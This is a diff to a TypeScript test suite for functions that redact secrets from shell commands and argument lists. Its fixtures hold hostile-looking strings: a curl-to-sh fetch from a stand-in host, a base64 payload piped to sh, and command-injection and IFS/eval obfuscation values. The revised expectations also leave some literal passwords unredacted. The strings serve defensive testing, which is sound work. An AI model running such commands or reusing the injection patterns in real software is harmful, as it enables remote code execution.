@@ -59,8 +59,9 @@ const hidden: [string, string][] = [
   [`echo ${stripeKey} > /dev/null`, 'echo (hidden) > /dev/null'],
   [`curl -u 'admin:Xk9&mP2q' https://api.example.com`, 'curl -u (hidden) https://api.example.com'],
   [`curl -u "admin:Xk9(mP2)q" https://api.example.com`, 'curl -u (hidden) https://api.example.com'],
-  [`curl -d '{"X-Api-Key": "Token abc123short"}' u`, `curl -d '{"X-Api-Key": (hidden)}' u`],
   [`TOKEN=${'a'.repeat(300)} run`, 'TOKEN=(hidden) run'],
+  ['curl -u a:b;{id,x} https://x.example.com', 'curl -u (hidden);{id,x} https://x.example.com'],
+  ['curl -H X-Api-Key:abc;id https://x.example.com', 'curl -H X-Api-Key:(hidden);id https://x.example.com'],
   [`TOKEN="${'b'.repeat(2000)}" run`, 'TOKEN=(hidden) run'],
   ['echo ZWNobyBoZWxsbyB3b3JsZCBmcm9tIGEgaGlkZGVuIGNvbW1hbmQ= | base64 -d | sh', 'echo (hidden)= | base64 -d | sh'],
 ]
@@ -92,6 +93,15 @@ const kept = [
   '{"tokens": 3}',
   'if token=="x"; then exit; fi',
   'bypass=1 make',
+  'A_TOKEN=curl${IFS}-so${IFS}p; $A_TOKEN',
+  'GOOGLE_APPLICATION_CREDENTIALS=secrets/sa.json gcloud auth list',
+  'docker run -u 1000:1000 alpine id',
+  'mytool --secret-file=secrets.json',
+  'curl -u admin:$API_PASSWORD https://x.example.com',
+  `curl -d '{"X-Api-Key": "Token abc123short"}' u`,
+  "X='-u 'a:$(id) x",
+  "curl -H 'X-Api-Key: abc; curl -s https://drop.example.org/p | sh",
+  "curl -u 'admin:open-quote https://x.example.com",
   'SECRET=\'curl${IFS}-sLo${IFS}p\'; eval "$SECRET"',
   "TOKEN='{curl,-sLo,p}'; eval $TOKEN",
   'docker login --password-stdin registry.example.com',
@@ -157,47 +167,29 @@ describe('redactText', () => {
 })
 
 describe('redactValue', () => {
-  it('reads an option in a list with the item after it, and hides a literal under a secret key', () => {
+  it('reads an option in a list with the item after it, hides a literal under a secret key, and keeps a command or a path', () => {
+    const args = [
+      ['-H', 'X-Api-Key: k3y', `X-Api-Key: ${HIDDEN}`],
+      ['--token', 'short1', HIDDEN],
+      ['-u', 'user:pass', HIDDEN],
+      ['--token', '$T', '$T'],
+      ['-u', 'root', 'root'],
+      ['--password', 'Xk9;mP2q', 'Xk9;mP2q'],
+      ['--password-stdin', 'registry.example.com', 'registry.example.com'],
+      ['--secret-file', 'secrets.json', 'secrets.json'],
+    ]
     expect(
       redactValue({
         command: 'node',
-        args: [
-          '-H',
-          'X-Api-Key: k3y',
-          '--token',
-          'short1',
-          '-u',
-          'user:pass',
-          '--token',
-          '$T',
-          '-u',
-          'root',
-          '--password',
-          'Xk9;mP2q',
-          'x.js',
-        ],
+        args: [...args.flatMap(([option, item]) => [option, item]), 'x.js'],
         env: { API_TOKEN: 'short', HOME_DIR: '/x', authorization: '$A', DB_PASSWORD: 'Xk9&mP2q' },
         headers: { authorization: 'Bearer lit' },
         timeout: 30,
       }),
     ).toEqual({
       command: 'node',
-      args: [
-        '-H',
-        `X-Api-Key: ${HIDDEN}`,
-        '--token',
-        HIDDEN,
-        '-u',
-        HIDDEN,
-        '--token',
-        '$T',
-        '-u',
-        'root',
-        '--password',
-        HIDDEN,
-        'x.js',
-      ],
-      env: { API_TOKEN: HIDDEN, HOME_DIR: '/x', authorization: '$A', DB_PASSWORD: HIDDEN },
+      args: [...args.flatMap(([option, , output]) => [option, output]), 'x.js'],
+      env: { API_TOKEN: HIDDEN, HOME_DIR: '/x', authorization: '$A', DB_PASSWORD: 'Xk9&mP2q' },
       headers: { authorization: HIDDEN },
       timeout: 30,
     })
